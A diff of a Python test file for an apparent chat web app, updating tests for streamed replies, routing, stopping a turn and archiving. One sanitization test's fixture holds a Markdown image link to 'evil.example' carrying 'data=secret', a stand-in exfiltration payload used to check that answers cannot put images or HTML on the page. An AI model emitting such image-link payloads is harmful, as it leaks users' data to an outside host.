@@ -5,12 +5,13 @@ and an answer back out, so everything between those two points stays real.
 """
 
 import asyncio
+import json
 from collections.abc import Awaitable, Callable
 from dataclasses import replace
 from datetime import UTC, datetime, timedelta
 from pathlib import Path
 from typing import Any
-from unittest.mock import Mock
+from unittest.mock import AsyncMock, Mock
 from uuid import uuid4
 
 import httpx
@@ -20,7 +21,7 @@ from langgraph.checkpoint.sqlite.aio import AsyncSqliteSaver
 from phoenix_fixture import write_trace
 from test_scheduled_run_history import write_record
 
-from oris.chat import create_oris_graph
+from oris.chat import RoutingDecision, create_oris_graph
 from oris.knowledge import KnowledgeRepository
 from oris.launch_agent import SERVICES, LaunchAgentPaths
 from oris.scheduled_run_history import ScheduledRunHistory
@@ -45,6 +46,17 @@ async def _search_not_used() -> BaseTool:
     raise AssertionError("this test should not reach Net-Razor")
 
 
+async def _ask(
+    client: httpx.AsyncClient, conversation: object, text: str, mode: str = "chat"
+) -> list[dict[str, Any]]:
+    """Send one message and return every line of the streamed reply."""
+    response = await client.post(
+        f"/api/chat/{conversation}", json={"text": text, "mode": mode}
+    )
+    assert response.status_code == 200, response.text
+    return [json.loads(line) for line in response.text.splitlines()]
+
+
 def _visit(
     tmp_path: Path,
     model: Mock,
@@ -53,6 +65,7 @@ def _visit(
         [], Awaitable[dict[str, BaseTool]]
     ] = _threatsyft_not_used,
     load_search: Callable[[], Awaitable[BaseTool]] = _search_not_used,
+    web_research_graph: Mock | None = None,
     **site: Any,
 ) -> Any:
     site.setdefault("knowledge", KnowledgeRepository(tmp_path / "knowledge.sqlite"))
@@ -73,7 +86,9 @@ def _visit(
     async def run() -> Any:
         database_path = tmp_path / "checkpoints.sqlite"
         async with AsyncSqliteSaver.from_conn_string(str(database_path)) as saver:
-            graph = create_oris_graph(Mock(), Mock(), Mock(), model, checkpointer=saver)
+            graph = create_oris_graph(
+                web_research_graph or Mock(), Mock(), Mock(), model, checkpointer=saver
+            )
             transport = httpx.ASGITransport(
                 app=create_app(
                     graph, database_path, load_threatsyft, load_search, **site
@@ -91,13 +106,16 @@ def test_a_message_is_answered_by_plain_chat_with_formatting(tmp_path: Path) -> 
     """The model answers directly, with no routing, and Markdown becomes HTML."""
     model = _model("This is **bold**.")
 
-    async def visit(client: httpx.AsyncClient) -> httpx.Response:
-        return await client.post(f"/api/chat/{uuid4()}", json={"text": "Hello"})
+    async def visit(client: httpx.AsyncClient) -> list[dict[str, Any]]:
+        return await _ask(client, uuid4(), "Hello")
 
-    response = _visit(tmp_path, model, visit)
+    *steps, outcome = _visit(tmp_path, model, visit)
 
-    assert response.status_code == 200
-    assert "<strong>bold</strong>" in response.json()["html"]
+    assert steps[0] == {"step": "Thinking"}
+    assert {"step": "direct chat"} in steps
+    assert "<strong>bold</strong>" in outcome["html"]
+    assert outcome["route"] == "chat"
+    assert outcome["chosen"] is False
     assert model.invoke.call_args.args[0][-1].content == "Hello"
     model.with_structured_output.return_value.invoke.assert_not_called()
 
@@ -108,7 +126,7 @@ def test_a_conversation_comes_back_and_stays_separate(tmp_path: Path) -> None:
     model = _model("An *answer*.")
 
     async def visit(client: httpx.AsyncClient) -> tuple[Any, Any]:
-        await client.post(f"/api/chat/{conversation}", json={"text": "<b>Hi</b>"})
+        await _ask(client, conversation, "<b>Hi</b>")
         kept = await client.get(f"/api/chat/{conversation}")
         empty = await client.get(f"/api/chat/{other}")
         return kept.json(), empty.json()
@@ -129,10 +147,10 @@ def test_an_answer_cannot_put_html_or_images_on_the_page(tmp_path: Path) -> None
         "![leak](https://evil.example/?data=secret)\n"
     )
 
-    async def visit(client: httpx.AsyncClient) -> httpx.Response:
-        return await client.post(f"/api/chat/{uuid4()}", json={"text": "Hello"})
+    async def visit(client: httpx.AsyncClient) -> list[dict[str, Any]]:
+        return await _ask(client, uuid4(), "Hello")
 
-    rendered = _visit(tmp_path, model, visit).json()["html"]
+    rendered = _visit(tmp_path, model, visit)[-1]["html"]
 
     assert "<script" not in rendered
     assert "<img" not in rendered
@@ -142,10 +160,10 @@ def test_a_table_in_an_answer_is_drawn_as_a_table(tmp_path: Path) -> None:
     """Models answer in tables often, and plain Markdown leaves them as pipes."""
     model = _model("| a | b |\n|---|---|\n| 1 | 2 |\n")
 
-    async def visit(client: httpx.AsyncClient) -> httpx.Response:
-        return await client.post(f"/api/chat/{uuid4()}", json={"text": "Hello"})
+    async def visit(client: httpx.AsyncClient) -> list[dict[str, Any]]:
+        return await _ask(client, uuid4(), "Hello")
 
-    assert "<table>" in _visit(tmp_path, model, visit).json()["html"]
+    assert "<table>" in _visit(tmp_path, model, visit)[-1]["html"]
 
 
 def test_a_failed_turn_says_why_and_leaves_no_trace(tmp_path: Path) -> None:
@@ -153,16 +171,71 @@ def test_a_failed_turn_says_why_and_leaves_no_trace(tmp_path: Path) -> None:
     conversation = uuid4()
     model = _model(RuntimeError("model offline"))
 
-    async def visit(client: httpx.AsyncClient) -> tuple[httpx.Response, Any]:
-        failed = await client.post(f"/api/chat/{conversation}", json={"text": "Hi"})
+    async def visit(client: httpx.AsyncClient) -> tuple[Any, Any]:
+        failed = await _ask(client, conversation, "Hi")
         history = await client.get(f"/api/chat/{conversation}")
-        return failed, history.json()
+        return failed[-1], history.json()
 
-    failed, history = _visit(tmp_path, model, visit)
+    knowledge = KnowledgeRepository(tmp_path / "knowledge.sqlite")
+    failed, history = _visit(tmp_path, model, visit, knowledge=knowledge)
 
-    assert failed.status_code == 502
-    assert "model offline" in failed.json()["error"]
+    assert "model offline" in failed["error"]
     assert history["messages"] == []
+    assert knowledge.count_by_source_ref(str(conversation)) == 0
+
+
+def test_auto_says_which_route_the_router_chose_and_archives_the_answer(
+    tmp_path: Path,
+) -> None:
+    """In Auto the router decides, and the reader is told what it decided."""
+    conversation = uuid4()
+    model = _model("Routed answer.")
+    model.with_structured_output.return_value.invoke.return_value = RoutingDecision(
+        route="chat", resolved_request="Hello"
+    )
+    knowledge = KnowledgeRepository(tmp_path / "knowledge.sqlite")
+
+    async def visit(client: httpx.AsyncClient) -> list[dict[str, Any]]:
+        return await _ask(client, conversation, "Hello", mode="auto")
+
+    outcome = _visit(tmp_path, model, visit, knowledge=knowledge)[-1]
+
+    assert outcome["route"] == "chat"
+    assert outcome["chosen"] is True
+    assert knowledge.count_by_source_ref(str(conversation)) == 1
+
+
+def test_stopping_a_turn_ends_it_and_archives_nothing(tmp_path: Path) -> None:
+    """Stop cancels the running turn; nothing it would have saved is saved."""
+    conversation = uuid4()
+    research = Mock()
+    research.ainvoke = AsyncMock(side_effect=lambda _: asyncio.Event().wait())
+    knowledge = KnowledgeRepository(tmp_path / "knowledge.sqlite")
+
+    async def visit(client: httpx.AsyncClient) -> tuple[Any, int, int]:
+        # The test client hands back a reply only once it is complete, so the
+        # request runs alongside while Stop is pressed.
+        asked = asyncio.create_task(_ask(client, conversation, "Q", "web_research"))
+        while (
+            stopped := await client.post(f"/api/chat/{conversation}/stop")
+        ).status_code == 404:
+            await asyncio.sleep(0.01)
+        outcome = (await asked)[-1]
+        nothing_left = await client.post(f"/api/chat/{conversation}/stop")
+        return outcome, stopped.status_code, nothing_left.status_code
+
+    outcome, stopped, nothing_left = _visit(
+        tmp_path,
+        _model("unused"),
+        visit,
+        web_research_graph=research,
+        knowledge=knowledge,
+    )
+
+    assert stopped == 204
+    assert "stopped" in outcome
+    assert nothing_left == 404
+    assert knowledge.count_by_source_ref(str(conversation)) == 0
 
 
 def test_saved_conversations_are_listed_newest_first_by_latest_request(
@@ -172,9 +245,9 @@ def test_saved_conversations_are_listed_newest_first_by_latest_request(
     earlier, later = str(uuid4()), str(uuid4())
 
     async def visit(client: httpx.AsyncClient) -> Any:
-        await client.post(f"/api/chat/{earlier}", json={"text": "First question"})
-        await client.post(f"/api/chat/{later}", json={"text": "Other topic"})
-        await client.post(f"/api/chat/{earlier}", json={"text": "Latest question"})
+        await _ask(client, earlier, "First question")
+        await _ask(client, later, "Other topic")
+        await _ask(client, earlier, "Latest question")
         return (await client.get("/api/conversations")).json()["conversations"]
 
     listed = _visit(tmp_path, _model("An answer."), visit)
@@ -200,7 +273,7 @@ def test_deleting_a_conversation_takes_its_answers_and_evidence_and_nothing_else
 
     async def visit(client: httpx.AsyncClient) -> tuple[int, Any, Any]:
         for thread in (doomed, kept):
-            await client.post(f"/api/chat/{thread}", json={"text": "Hello"})
+            await _ask(client, thread, "Hello")
         deleted = await client.delete(f"/api/chat/{doomed}")
         listed = (await client.get("/api/conversations")).json()["conversations"]
         history = (await client.get(f"/api/chat/{doomed}")).json()["messages"]
@@ -214,7 +287,7 @@ def test_deleting_a_conversation_takes_its_answers_and_evidence_and_nothing_else
     assert listed == [kept]
     assert history == []
     assert knowledge.count_by_source_ref(doomed) == 0
-    assert knowledge.count_by_source_ref(kept) == 1
+    assert knowledge.count_by_source_ref(kept) == 2
     assert [report.thread_id for report in evidence.recent()] == [kept]
 
 
@@ -428,16 +501,16 @@ def test_threatsyft_being_unavailable_says_why_and_chat_still_works(
     async def unavailable() -> dict[str, BaseTool]:
         raise ValueError("THREATSYFT_ROOT is required")
 
-    async def visit(client: httpx.AsyncClient) -> tuple[httpx.Response, int]:
+    async def visit(client: httpx.AsyncClient) -> tuple[httpx.Response, Any]:
         failed = await client.post("/api/tools/enrich", json={"indicator": "8.8.8.8"})
-        chat = await client.post(f"/api/chat/{uuid4()}", json={"text": "Hello"})
-        return failed, chat.status_code
+        chat = await _ask(client, uuid4(), "Hello")
+        return failed, chat[-1]
 
-    failed, chat_status = _visit(tmp_path, _model("Hi."), visit, unavailable)
+    failed, chat = _visit(tmp_path, _model("Hi."), visit, unavailable)
 
     assert failed.status_code == 502
     assert "THREATSYFT_ROOT is required" in failed.json()["error"]
-    assert chat_status == 200
+    assert "Hi." in chat["html"]
 
 
 def test_the_status_page_reports_providers_and_catalogs(tmp_path: Path) -> None:
@@ -869,18 +942,18 @@ def test_net_razor_being_unavailable_says_why_and_chat_still_works(
     async def broken() -> BaseTool:
         raise FileNotFoundError("Net-Razor Python executable not found")
 
-    async def visit(client: httpx.AsyncClient) -> tuple[httpx.Response, httpx.Response]:
+    async def visit(client: httpx.AsyncClient) -> tuple[httpx.Response, Any]:
         search = await client.post(
             "/api/search", json={"query": "a", "sources": ["hn"]}
         )
-        chat = await client.post(f"/api/chat/{uuid4()}", json={"text": "Hello"})
-        return search, chat
+        chat = await _ask(client, uuid4(), "Hello")
+        return search, chat[-1]
 
     search, chat = _visit(tmp_path, _model("Hi."), visit, load_search=broken)
 
     assert search.status_code == 502
     assert "Net-Razor Python executable not found" in search.json()["error"]
-    assert chat.status_code == 200
+    assert "Hi." in chat["html"]
 
 
 def test_activity_lists_runs_newest_first_and_narrows_to_one_conversation(
